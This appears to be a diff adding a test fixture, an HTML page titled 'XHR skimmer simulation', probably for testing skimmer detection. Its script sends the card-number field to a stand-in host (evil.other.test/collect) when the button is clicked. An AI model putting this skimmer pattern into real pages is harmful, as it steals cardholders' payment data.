@@ -1,0 +1,23 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>XHR skimmer simulation</title>
+  </head>
+  <body>
+    <form>
+      <label for="card">Card number</label>
+      <input id="card" autocomplete="cc-number" />
+      <button type="button">Continue</button>
+    </form>
+    <script>
+      const field = document.querySelector("#card");
+      document.querySelector("button").addEventListener("click", () => {
+        const request = new XMLHttpRequest();
+        request.open("POST", "http://evil.other.test/collect");
+        request.send(field.value);
+      });
+    </script>
+  </body>
+</html>
